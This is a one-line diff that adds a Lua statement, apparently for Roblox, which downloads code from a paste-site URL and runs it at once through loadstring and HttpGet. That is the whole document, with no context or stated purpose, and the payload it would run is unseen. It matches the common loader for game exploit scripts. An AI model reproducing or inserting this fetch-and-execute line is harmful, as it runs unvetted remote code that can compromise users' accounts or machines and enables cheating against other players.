@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://pastefy.app/xboWbK7P/raw"))()
